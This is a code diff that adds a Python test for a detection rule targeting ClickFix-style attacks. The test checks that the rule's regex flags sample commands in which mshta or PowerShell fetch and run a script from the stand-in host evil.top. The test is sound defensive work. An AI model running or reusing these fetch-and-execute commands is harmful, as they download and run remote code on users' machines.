@@ -140,6 +140,20 @@ def test_lsass():
         assert lsass(image, cmd) == want, (cmd, lsass(image, cmd), want)
 
 
+# ---------- ClickFix ----------
+def test_clickfix_labels():
+    text = (ROOT / "cql/command-and-control/clickfix-runmru-powershell-c2.cql").read_text()
+    line = next(l for l in text.splitlines() if "Remote Script Fetch" in l)
+    rx = re.search(r"CommandLine=/(.*)/i \|", line).group(1)
+    for cmd in (
+        r'"C:\Windows\System32\mshta.exe" https://evil.top/x.hta',
+        r"powershell -c irm 'https://evil.top/a' | iex",
+        r'powershell -w h -c "irm https://evil.top/a|iex"',
+    ):
+        assert re.search(rx, cmd, re.I), cmd
+    assert not re.search(rx, "powershell -c Get-Date", re.I)
+
+
 if __name__ == "__main__":
     failed = 0
     for name, fn in list(globals().items()):
